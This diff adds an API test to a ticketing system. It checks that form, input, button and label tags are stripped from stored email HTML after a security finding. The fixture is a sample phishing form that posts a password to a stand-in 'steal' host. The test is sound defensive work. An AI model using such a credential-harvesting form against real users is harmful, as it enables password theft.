@@ -133,6 +133,37 @@ test.describe("Ticket detail API — what it returns", () => {
     expect(ticket.bodyHtmlSanitized).toContain('href="https://example.com/ok"');
   });
 
+  // The write half of the 2026-11-22 security finding. `<form>` and `<input>`
+  // run no code, so DOMPurify's defaults kept them and a stranger's email could
+  // render a credential prompt on `/tickets/:id`. `FORBIDDEN_BODY_HTML_TAGS` in
+  // `core/sanitize-html.ts` is what refuses them, and this proves the *stored*
+  // column no longer carries them while the raw one still does.
+  //
+  // The render pass has its own test in `TicketBody.test.tsx`, because a row
+  // written before that list existed still reaches the component.
+  test("strips form UI from the stored column, keeping the evidence raw", async ({
+    request,
+  }) => {
+    const formHtml =
+      '<form action="https://elsewhere.example/steal" method="post">' +
+      "<label>Password</label><input name=\"password\" type=\"password\">" +
+      "<button>Verify</button></form><p>Real message</p>";
+    const created = await sendEmailExpectingNewTicket(request, {
+      ...newInboundEmail("detail-form-html"),
+      bodyHtml: formHtml,
+    });
+
+    expect(created.bodyHtml).toContain("<form");
+
+    await signInViaApi(request, AGENT);
+    const { ticket } = await (await readTicket(request, created.id)).json();
+
+    for (const tag of ["<form", "<input", "<button", "<label"]) {
+      expect(ticket.bodyHtmlSanitized).not.toContain(tag);
+    }
+    expect(ticket.bodyHtmlSanitized).toContain("<p>Real message</p>");
+  });
+
   test("answers the plain-text body as the sender wrote it", async ({
     request,
   }) => {
